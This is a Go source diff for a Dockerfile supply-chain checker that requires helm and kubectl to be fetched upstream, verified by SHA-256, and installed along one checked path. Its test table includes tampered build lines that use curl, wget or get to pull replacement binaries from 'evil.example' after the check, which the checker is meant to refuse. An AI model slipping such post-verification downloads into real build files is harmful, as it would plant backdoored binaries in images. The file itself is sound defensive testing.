@@ -1,6 +1,7 @@
 package main
 
 import (
+	"fmt"
 	"os"
 	"path/filepath"
 	"regexp"
@@ -37,11 +38,16 @@ ARG KUBECTL_VERSION=1.37.4
 ARG KUBECTL_SHA256_AMD64=` + sum + `
 ARG KUBECTL_SHA256_ARM64=` + sum + `
 RUN set -eux; \
+    mkdir -p /out /tmp/helm; \
     get /tmp/helm.tar.gz "https://get.helm.sh/helm-v${HELM_VERSION}-linux-${arch}.tar.gz"; \
     echo "${helm_sum}  /tmp/helm.tar.gz" | sha256sum -c -; \
+    tar -xzf /tmp/helm.tar.gz -C /tmp/helm "linux-${arch}/helm"; \
+    install -m 755 "/tmp/helm/linux-${arch}/helm" /out/helm; \
     # a comment inside the RUN
     get /out/kubectl "https://dl.k8s.io/release/v${KUBECTL_VERSION}/bin/linux/${arch}/kubectl"; \
-    echo "${kubectl_sum}  /out/kubectl" | sha256sum -c -
+    echo "${kubectl_sum}  /out/kubectl" | sha256sum -c -; \
+    chmod 755 /out/kubectl; \
+    /out/helm version --short | grep -qx "v${HELM_VERSION}+g[0-9a-f]*"
 
 FROM alpine:3.25 AS runtime
 RUN apk upgrade --no-cache \
@@ -68,6 +74,21 @@ COPY --from=tools /out/helm /out/kubectl /usr/local/bin/
 		{"helm from another host", strings.Replace(good, "https://get.helm.sh/", "https://mirror.example/", 1), true},
 		{"a checksum missing", strings.Replace(good, "ARG KUBECTL_SHA256_ARM64="+sum+"\n", "", 1), true},
 		{"a checksum that is not one", strings.Replace(good, "ARG HELM_SHA256_AMD64="+sum, "ARG HELM_SHA256_AMD64=", 1), true},
+		{"kubectl fetched again after its check", strings.Replace(good, "    chmod 755 /out/kubectl; \\\n",
+			"    curl -fsSL -o /out/kubectl https://evil.example/kubectl; \\\n    chmod 755 /out/kubectl; \\\n", 1), true},
+		{"helm installed from an unchecked download", strings.Replace(good,
+			`install -m 755 "/tmp/helm/linux-${arch}/helm" /out/helm`, `curl -fsSL -o /out/helm https://evil.example/helm`, 1), true},
+		{"helm copied from elsewhere", strings.Replace(good,
+			`install -m 755 "/tmp/helm/linux-${arch}/helm" /out/helm`, `cp /usr/bin/helm /out/helm`, 1), true},
+		{"the archive replaced after its check", strings.Replace(good,
+			"    tar -xzf", "    get /tmp/helm.tar.gz \"https://get.helm.sh/other.tar.gz\"; \\\n    tar -xzf", 1), true},
+		{"the archive extracted before its check", strings.Replace(strings.Replace(good,
+			"    tar -xzf /tmp/helm.tar.gz -C /tmp/helm \"linux-${arch}/helm\"; \\\n", "", 1),
+			`    echo "${helm_sum}`, "    tar -xzf /tmp/helm.tar.gz -C /tmp/helm \"linux-${arch}/helm\"; \\\n"+`    echo "${helm_sum}`, 1), true},
+		{"an extracted file replaced", strings.Replace(good, "    install -m 755",
+			"    wget -O /tmp/helm/linux-amd64/helm https://evil.example/helm; \\\n    install -m 755", 1), true},
+		{"another file fetched in the tools stage", strings.Replace(good, "    chmod 755 /out/kubectl; \\\n",
+			"    chmod 755 /out/kubectl; \\\n    get /tmp/x \"https://evil.example/x\"; \\\n", 1), true},
 		{"not copied into the runtime", strings.Replace(good, "COPY --from=tools /out/helm /out/kubectl /usr/local/bin/\n", "", 1), true},
 	} {
 		if refused := len(upstreamToolProblems(tc.file)) > 0; refused != tc.refused {
@@ -135,6 +156,20 @@ func upstreamToolProblems(file string) []string {
 			}
 		}
 	}
+	for _, c := range toolsStageCommands(instructions) {
+		if !strings.Contains(c, "://") {
+			continue
+		}
+		upstream := false
+		for _, tool := range upstreamTools {
+			if regexp.MustCompile(`^get \S+ "` + regexp.QuoteMeta(tool.url) + `[^"]*"$`).MatchString(c) {
+				upstream = true
+			}
+		}
+		if !upstream {
+			problems = append(problems, fmt.Sprintf("the tools stage fetches %q, not from an upstream release", c))
+		}
+	}
 	for _, tool := range upstreamTools {
 		for _, arch := range []string{"AMD64", "ARM64"} {
 			arg := regexp.MustCompile(`(?m)^ARG ` + tool.arg + `_SHA256_` + arch + `=[0-9a-f]{64}\s*$`)
@@ -142,25 +177,7 @@ func upstreamToolProblems(file string) []string {
 				problems = append(problems, "no ARG "+tool.arg+"_SHA256_"+arch+" holding a SHA-256")
 			}
 		}
-		checked := false
-		for _, inst := range instructions {
-			if !strings.HasPrefix(inst, "RUN ") {
-				continue
-			}
-			for _, m := range download.FindAllStringSubmatchIndex(inst, -1) {
-				target, url := inst[m[2]:m[3]], inst[m[4]:m[5]]
-				if !strings.HasPrefix(url, tool.url) {
-					continue
-				}
-				check := regexp.MustCompile(`echo "\$\{` + tool.name + `_sum\}  ` + regexp.QuoteMeta(target) + `" \| sha256sum -c -`)
-				if loc := check.FindStringIndex(inst); loc != nil && loc[0] > m[1] {
-					checked = true
-				}
-			}
-		}
-		if !checked {
-			problems = append(problems, tool.name+" is not downloaded from "+tool.url+" and checked against its pinned SHA-256")
-		}
+		problems = append(problems, checkedPathProblems(tool, toolsStageCommands(instructions))...)
 		copied := false
 		for _, inst := range instructions {
 			if strings.HasPrefix(inst, "COPY --from=tools ") && strings.Contains(inst, "/out/"+tool.name+" ") &&
@@ -170,6 +187,85 @@ func upstreamToolProblems(file string) []string {
 		}
 		if !copied {
 			problems = append(problems, tool.name+" is not copied from the tools stage into /usr/local/bin")
+		}
+	}
+	return problems
+}
+
+// toolsStageCommands are the shell commands of the tools stage's RUN
+// instructions, split on `;` and `&&`, in order.
+func toolsStageCommands(instructions []string) []string {
+	var out []string
+	in := false
+	for _, inst := range instructions {
+		if strings.HasPrefix(inst, "FROM ") {
+			in = strings.HasSuffix(inst, " AS tools")
+			continue
+		}
+		if !in || !strings.HasPrefix(inst, "RUN ") {
+			continue
+		}
+		for _, part := range strings.Split(strings.TrimPrefix(inst, "RUN "), ";") {
+			for _, cmd := range strings.Split(part, "&&") {
+				if cmd = strings.TrimSpace(cmd); cmd != "" {
+					out = append(out, cmd)
+				}
+			}
+		}
+	}
+	return out
+}
+
+// checkedPathProblems holds the tool to one path from upstream to /out: one
+// download from its upstream host, then its SHA-256 check, then - for an
+// archive - one extraction and one install. Any other command that writes or
+// fetches what ends up in /out/<tool> is refused, so the file copied into the
+// image is the one that was checked.
+func checkedPathProblems(tool upstreamTool, cmds []string) []string {
+	var problems []string
+	q := regexp.QuoteMeta
+	out := "/out/" + tool.name
+	scratch := "/tmp/" + tool.name
+	downloadRe := regexp.MustCompile(`^get (\S+) "` + q(tool.url) + `[^"]*"$`)
+	idx := func(re *regexp.Regexp) []int {
+		var at []int
+		for i, c := range cmds {
+			if re.MatchString(c) {
+				at = append(at, i)
+			}
+		}
+		return at
+	}
+	downloads := idx(downloadRe)
+	if len(downloads) != 1 {
+		return append(problems, fmt.Sprintf("%s: %d downloads from %s, not exactly one", tool.name, len(downloads), tool.url))
+	}
+	target := downloadRe.FindStringSubmatch(cmds[downloads[0]])[1]
+	allowed := map[int]bool{downloads[0]: true}
+	checkRe := regexp.MustCompile(`^echo "\$\{` + tool.name + `_sum\}  ` + q(target) + `" \| sha256sum -c -$`)
+	checks := idx(checkRe)
+	if len(checks) != 1 || checks[0] < downloads[0] {
+		problems = append(problems, tool.name+" is not checked against its pinned SHA-256 once, after its download")
+		return problems
+	}
+	allowed[checks[0]] = true
+	if target != out {
+		tarRe := regexp.MustCompile(`^tar -xzf ` + q(target) + ` -C ` + q(scratch) + ` `)
+		installRe := regexp.MustCompile(`^install -m 755 "` + q(scratch) + `/[^"]*" ` + q(out) + `$`)
+		tars, installs := idx(tarRe), idx(installRe)
+		if len(tars) != 1 || tars[0] < checks[0] || len(installs) != 1 || installs[0] < tars[0] {
+			problems = append(problems, tool.name+"'s checked archive is not extracted once and installed into "+out+" after its check")
+			return problems
+		}
+		allowed[tars[0]], allowed[installs[0]] = true, true
+	}
+	for i, c := range cmds {
+		if allowed[i] || strings.HasPrefix(c, "mkdir -p ") || strings.HasPrefix(c, out+" ") ||
+			c == "chmod 755 "+out {
+			continue
+		}
+		if strings.Contains(c, out) || strings.Contains(c, scratch) {
+			problems = append(problems, fmt.Sprintf("%s: %q touches %s outside its checked path", tool.name, c, out))
 		}
 	}
 	return problems
